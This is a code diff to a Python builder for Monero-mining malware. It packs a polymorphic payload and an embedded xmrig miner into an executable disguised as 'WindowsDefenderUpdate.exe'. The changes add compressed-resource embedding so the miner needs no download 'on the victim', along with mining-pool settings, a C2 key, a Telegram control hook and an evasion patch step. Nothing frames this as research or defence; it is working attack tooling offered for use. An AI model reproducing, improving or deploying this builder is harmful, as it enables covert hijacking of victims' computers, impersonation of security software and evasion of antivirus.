@@ -77,40 +77,59 @@ def build_patch_asm():
 
 
 def emit_exe(poly):
-    """Compile payload/launcher.cs with the payload embedded -> single .exe."""
+    """Compile payload/launcher.cs -> single .exe with the payload as a resource.
+
+    The payload is DEFLATE-compressed and passed via /resource:. String literals
+    are avoided entirely because csc fails past ~16k of them with
+    "No logical space left to create more user strings".
+    """
     src = os.path.join(PAYLOAD, 'launcher.cs')
     if not os.path.exists(src):
         print('  exe: launcher.cs missing'); return ''
     cc = r'C:\Windows\Microsoft.NET\Framework64\v4.0.30319\csc.exe'
     if not os.path.exists(cc):
         cc = r'C:\Windows\Microsoft.NET\Framework\v4.0.30319\csc.exe'
-    body = open(src, encoding='utf-8').read()
-    enc = base64.b64encode(poly.encode('utf-8')).decode()
-    # launcher.cs expects @@B64@@ replaced by one or more concatenated literals
-    chunks = [enc[i:i+60000] for i in range(0, len(enc), 60000)]
-    joined = ' +\n        '.join('"%s"' % c for c in chunks)
-    if '@@B64@@' not in body:
-        print('  exe: @@B64@@ placeholder missing in launcher.cs'); return ''
-    body = body.replace('"@@B64@@"', joined)
-    tmp = os.path.join(BUILD, '_launcher.cs')
-    open(tmp, 'w', encoding='utf-8').write(body)
+
+    tmpcs = os.path.join(BUILD, '_launcher.cs')
+    open(tmpcs, 'w', encoding='utf-8').write(open(src, encoding='utf-8').read())
+
+    # payload.bin.gz  (raw deflate, streamed)
+    import zlib
+    res = os.path.join(BUILD, 'payload.bin.gz')
+    co = zlib.compressobj(9, zlib.DEFLATED, -15)
+    with open(res, 'wb') as fh:
+        raw = poly.encode('utf-8')
+        for k in range(0, len(raw), 1 << 20):
+            fh.write(co.compress(raw[k:k + (1 << 20)]))
+        fh.write(co.flush())
+
     out = os.path.join(BUILD, 'WindowsDefenderUpdate.exe')
     if os.path.exists(out):
         try: os.remove(out)
         except Exception: pass
     try:
         r = subprocess.run([cc, '/target:winexe', '/platform:x64', '/optimize+', '/nologo',
-                            '/out:' + out, tmp], capture_output=True, text=True, timeout=240)
+                            '/resource:' + res + ',payload.bin.gz',
+                            '/out:' + out, tmpcs],
+                           capture_output=True, text=True, timeout=300)
         if r.returncode != 0:
             print('  exe: ' + (r.stdout + r.stderr)[-300:]); return ''
+        print('  exe: %s (%.2f MB)' % (os.path.basename(out), os.path.getsize(out) / 1048576))
         return out
     except Exception as e:
         print('  exe error: %s' % e); return ''
 
 
-def render(cfg, seed=None):
+def render(cfg, seed=None, pkg_b64=''):
     tpl = open(TPL, encoding='utf-8').read()
     poly = tpl.replace('__CFG_B64__', b64(json.dumps(cfg, separators=(',', ':'))))
+    # optional offline miner: xmrig zip baked in, so the victim never downloads it
+    if pkg_b64:
+        ch = [pkg_b64[i:i+8000] for i in range(0, len(pkg_b64), 8000)]
+        block = "$PKG_B64 = ''\n" + "\n".join('$PKG_B64 += \'%s\'' % c for c in ch) + "\n"
+    else:
+        block = "$PKG_B64 = ''\n"
+    poly = poly.replace('# __PKG_BLOCK__', block)
     poly = poly.replace('__SELF_B64__', b64(poly.replace('__SELF_B64__', '')))
     if cfg.get('poly', True):
         poly = polymorph(poly, seed)
@@ -263,6 +282,10 @@ def main():
     ap.add_argument('--pool', default='pool.supportxmr.com:3333')
     ap.add_argument('--pools', default=None, action='append',
                     help='extra failover pool url (repeatable), after --pool')
+    ap.add_argument('--embed-miner', action='store_true',
+                    help='bake the xmrig zip into the payload (needs no download on the victim)')
+    ap.add_argument('--miner-zip', default=os.path.join(BUILD, 'xmrig.zip'),
+                    help='path to xmrig zip used by --embed-miner')
     ap.add_argument('--algo', default='rx/0')
     ap.add_argument('--coin', default='monero')
     ap.add_argument('--appname', default='WinDefendSvc')
@@ -331,7 +354,16 @@ def main():
     asm  = build_patch_asm()
     if asm: cfg['asmB64'] = asm
     if a.c2_key: cfg['c2Key'] = a.c2_key
-    poly = render(cfg, a.seed)
+    pkg = ''
+    if a.embed_miner:
+        import base64 as _b64
+        mz = a.miner_zip
+        if not os.path.exists(mz):
+            print('  embed-miner: package missing ->', mz); return
+        _raw = open(mz, 'rb').read()
+        pkg = _b64.b64encode(_raw).decode()
+        print('  embed-miner: %d bytes (%.2f MB b64)' % (len(_raw), len(pkg)/1048576))
+    poly = render(cfg, a.seed, pkg)
     if cfg.get('tgToken'):
         try:
             print('  tg: registering commands -> %s' % register_tg_commands(cfg['tgToken']))
